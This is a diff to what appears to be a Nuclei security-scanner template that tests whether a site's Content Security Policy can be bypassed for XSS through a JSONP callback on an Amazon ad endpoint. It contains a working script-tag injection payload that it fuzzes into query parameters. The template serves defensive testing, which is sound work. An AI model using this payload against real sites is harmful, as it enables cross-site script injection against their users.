@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,amazon-aax-eu,vuln
 
+  description: The website's Content Security Policy (CSP) can be bypassed. This weakens protection against malicious code injection, like XSS attacks, potentially compromising user data. The IT or development team should review and strengthen the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "amazon-adsystem.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "amazon-adsystem.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: amazon_aax_eu_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: amazon_aax_eu_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://aax-eu.amazon.com/e/xsp/getAdj?callback=alert(1)-"></script>'
+  payloads:
+    injection:
+    - '<script src="https://aax-eu.amazon.com/e/xsp/getAdj?callback=alert(1)-"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "amazon_aax_eu_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "amazon_aax_eu_csp_xss == true"
 # digest: 490a004630440220111bedcfc4032427f91bce6008bdf6ad79f5d1d932f291d97327d0d95aeb5e57022053e146e9eb1555597d5078dda6425b31fb35363c1804639ae76fcb73117280f8:922c64590222798bb761d5b6d8e72950
